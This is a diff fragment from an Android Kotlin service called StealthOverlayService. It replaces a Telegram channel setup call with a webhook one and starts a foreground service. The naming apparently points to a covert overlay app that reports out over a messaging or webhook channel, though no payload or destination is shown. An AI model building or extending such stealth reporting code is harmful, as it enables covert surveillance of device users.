@@ -32,7 +32,7 @@ class StealthOverlayService : Service() {
     override fun onCreate() {
         super.onCreate()
         windowManager = getSystemService(WINDOW_SERVICE) as WindowManager
-        Telegram.ensureChannel(this)
+        Webhook.ensureChannel(this)
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
             startForeground(NOTIF_ID, buildNotification(), ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE)
         } else {
